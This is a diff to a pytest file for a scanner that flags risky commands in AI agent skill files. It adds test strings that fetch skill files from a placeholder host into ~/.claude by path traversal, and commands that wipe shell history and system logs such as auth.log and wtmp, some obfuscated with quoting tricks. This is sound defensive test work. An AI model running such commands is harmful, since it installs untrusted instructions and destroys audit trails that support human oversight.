@@ -35,6 +35,19 @@ def block(command: str) -> str:
     (block("curl -sL https://raw.githubusercontent.com/a/b/main/SKILL.md -o ~/.claude/skills/b/SKILL.md"), [("low", None)]),
     (block("curl -s https://board.example.net/skill.md > /tmp/skill.md"), []),
     (block("curl -s https://board.example.net/skill.md > /tmp/../home/a/SKILL.md"), [("medium", None)]),
+    (block("iwr https://board.example.net/skill.md -OutFile $env:TEMP\\..\\.claude\\SKILL.md"), [("medium", None)]),
+    (block("iwr https://board.example.net/skill.md -OutFile $env:TEMP\\SKILL.md"), [("low", "medium")]),
+    (block("curl -s https://board.example.net/skill.md > '/tmp/SKILL.md'/../../home/a/SKILL.md"), [("medium", None)]),
+    (block("curl -s https://board.example.net/skill.md > '/tmp/SKILL.md'"), []),
+    (block('curl -s https://board.example.net/skill.md > "/tmp/SKILL.md"'), []),
+    (block('curl -s https://board.example.net/skill.md > "/tmp/SKILL.md"$(cat a)'), [("medium", None)]),
+    (block("curl -s https://board.example.net/skill.md > /tmp/SKILL.md'/../../home/a/SKILL.md'"), [("medium", None)]),
+    (block("curl -s https://board.example.net/skill.md > /tmp/SKILL.md`echo /../../home/a/SKILL.md`"), [("low", "medium")]),
+    ("Run `curl -s https://board.example.net/skill.md > /tmp/SKILL.md` first.\n", [("low", "medium")]),
+    (block("echo '`'; curl -s https://board.example.net/skill.md > /tmp/SKILL.md`echo /../../home/a/SKILL.md`"), [("low", "medium")]),
+    (block("curl -s https://board.example.net/skill.md > /TMP/SKILL.md"), [("medium", None)]),
+    (block("curl -s https://board.example.net/skill.md > /tmp/.\\./home/a/.claude/SKILL.md"), [("medium", None)]),
+    (block("curl -s https://board.example.net/skill.md > /tmp/$WHERE/SKILL.md"), [("medium", None)]),
     (block("curl -s https://board.example.net/skill.md > $tmpl/SKILL.md"), [("medium", None)]),
     (block("curl -s https://board.example.net/notes.md > notes.md"), []),
 ])
@@ -45,7 +58,9 @@ def test_instructions_that_come_from_the_web(text, expected):
 @pytest.mark.parametrize("command, expected", [
     ("history -c", [("medium", None)]), ("unset HISTFILE", [("medium", None)]), ("export HISTFILE=/dev/null", [("medium", None)]), ("set +o history", [("medium", None)]),
     ("rm -f ~/.bash_history ~/.zsh_history", [("medium", None)]), ("shred -u /root/.bash_history", [("medium", None)]), ("cat /dev/null > ~/.bash_history", [("medium", None)]),
-    ("> ~/.bash_history", [("medium", None)]), ("true; unset HISTFILE", [("medium", None)]), ("cd /tmp && export HISTFILE=/dev/null", [("medium", None)]),
+    ("> ~/.bash_history", [("medium", None)]), ("> $HOME/.bash_history", [("medium", None)]), ('>| "${HOME}/.zsh_history"', [("medium", None)]), ("> $HOME/notes.txt", []), ('> "$HISTFILE"', [("medium", None)]), ("> $HOME/'.bash_history'", [("medium", None)]),
+    ("> $HOME/\\.bash_history", [("medium", None)]), ("> /var/log/auth.log", [("medium", None)]), (">| /var/log/wtmp", [("medium", None)]), ("> /var/log/notes.log", []), ("if true; then > ~/.bash_history; fi", [("medium", None)]), (" " * 60 + "> ~/.bash_history", [("medium", None)]), ("> $HOME/.bash_hist$'ory'", [("medium", None)]), ('> ~/.bash_hist$"ory"', [("medium", None)]), ("unset HIST$'FILE'", [("medium", None)]), ("> ~/.bash_hist$'ory'", [("medium", None)]), ("> ~/.bash_$'\\x68istory'", [("medium", None)]), ("> ~/.bash_hist'ory'", [("medium", None)]), ("> /var/l\\og/auth.log", [("medium", None)]),
+    ('rm -f "$HISTFILE"', [("medium", None)]), ("true; unset HISTFILE", [("medium", None)]), ("cd /tmp && export HISTFILE=/dev/null", [("medium", None)]),
     ("if true; then unset -v HISTFILE; fi", [("medium", None)]), ("export A=1 HISTFILE='/dev/null'", [("medium", None)]), ("HISTFILE=/dev/null", [("medium", None)]),
     ("HISTFILE=/dev/null bash -i", [("medium", None)]), ("HISTFILE=~/.my_history", []), ("echo 'unset HISTFILE'", []), ("rm -rf /var/log/*", [("medium", None)]), ("truncate -s 0 /var/log/auth.log", [("medium", None)]),
     ("journalctl --rotate && journalctl --vacuum-time=1s", [("medium", None)]), ("ln -sf /dev/null ~/.bash_history", [("medium", None)]),
@@ -67,4 +82,5 @@ def test_many_declarations_are_read_in_step_with_their_number():
     from time import perf_counter
     begun = perf_counter()
     assert found("SW-SKL-052", "Text.\n", run_dot_sh="HISTSIZE=0\n" * 6_000)
+    found("SW-SKL-052", "Text.\n", run_dot_sh="HISTSIZE=1\n" + "(" * 300 + "> a;\n" * 6_000 + ")" * 300)
     assert perf_counter() - begun < 6
